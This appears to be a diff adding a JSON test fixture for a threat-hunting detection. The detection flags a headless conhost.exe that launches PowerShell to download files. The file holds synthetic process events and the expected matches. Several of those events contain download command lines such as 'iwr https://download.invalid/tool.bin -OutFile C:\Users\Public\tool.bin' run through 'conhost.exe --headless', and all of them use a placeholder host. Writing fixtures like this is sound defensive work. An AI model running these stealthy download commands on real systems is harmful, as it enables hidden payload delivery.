@@ -1,0 +1,90 @@
+{
+  "id": "TH-2026-0037",
+  "question": "Did a headless Windows console launch PowerShell with a download command?",
+  "interpretation": "Review the complete process lineage and command lines, downloaded artifacts, network activity, and any follow-on persistence. Approved deployment or developer automation can use headless consoles, so validate the parent workflow, account, and device role before treating a result as malicious.",
+  "window_days": 7,
+  "cases": [
+    {
+      "case": "Headless console PowerShell web request",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "FileName": "powershell.exe",
+          "FolderPath": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0",
+          "ProcessCommandLine": "powershell.exe -NoProfile -Command iwr https://download.invalid/tool.bin -OutFile C:\\\\Users\\\\Public\\\\tool.bin",
+          "InitiatingProcessFileName": "conhost.exe",
+          "InitiatingProcessFolderPath": "C:\\\\Windows\\\\System32",
+          "InitiatingProcessCommandLine": "conhost.exe --headless powershell -c <synthetic-command>",
+          "ReportId": 3701
+        }
+      ],
+      "expect": [
+        {
+          "ReportId": 3701
+        }
+      ]
+    },
+    {
+      "case": "Interactive console PowerShell web request",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "FileName": "powershell.exe",
+          "ProcessCommandLine": "powershell.exe -Command Invoke-WebRequest https://download.invalid/approved.bin",
+          "InitiatingProcessFileName": "conhost.exe",
+          "InitiatingProcessCommandLine": "conhost.exe powershell -c <synthetic-command>",
+          "ReportId": 3702
+        }
+      ],
+      "expect": []
+    },
+    {
+      "case": "Headless console PowerShell without download",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "FileName": "powershell.exe",
+          "ProcessCommandLine": "powershell.exe -NoProfile -Command Get-Date",
+          "InitiatingProcessFileName": "conhost.exe",
+          "InitiatingProcessCommandLine": "conhost.exe --headless powershell -c <synthetic-command>",
+          "ReportId": 3703
+        }
+      ],
+      "expect": []
+    },
+    {
+      "case": "Case boundary headless PowerShell download",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "FileName": "POWERSHELL.EXE",
+          "ProcessCommandLine": "POWERSHELL.EXE -COMMAND Invoke-WebRequest https://download.invalid/boundary.bin",
+          "InitiatingProcessFileName": "CONHOST.EXE",
+          "InitiatingProcessCommandLine": "CONHOST.EXE --HEADLESS POWERSHELL -c <synthetic-command>",
+          "ReportId": 3704
+        }
+      ],
+      "expect": [
+        {
+          "ReportId": 3704
+        }
+      ]
+    },
+    {
+      "case": "Stale headless PowerShell download",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "FileName": "powershell.exe",
+          "ProcessCommandLine": "powershell.exe -Command iwr https://download.invalid/old.bin",
+          "InitiatingProcessFileName": "conhost.exe",
+          "InitiatingProcessCommandLine": "conhost.exe --headless powershell -c <synthetic-command>",
+          "ReportId": 3705,
+          "age_seconds": 604801
+        }
+      ],
+      "expect": [],
+      "sigma": "skip"
+    }
+  ]
+}
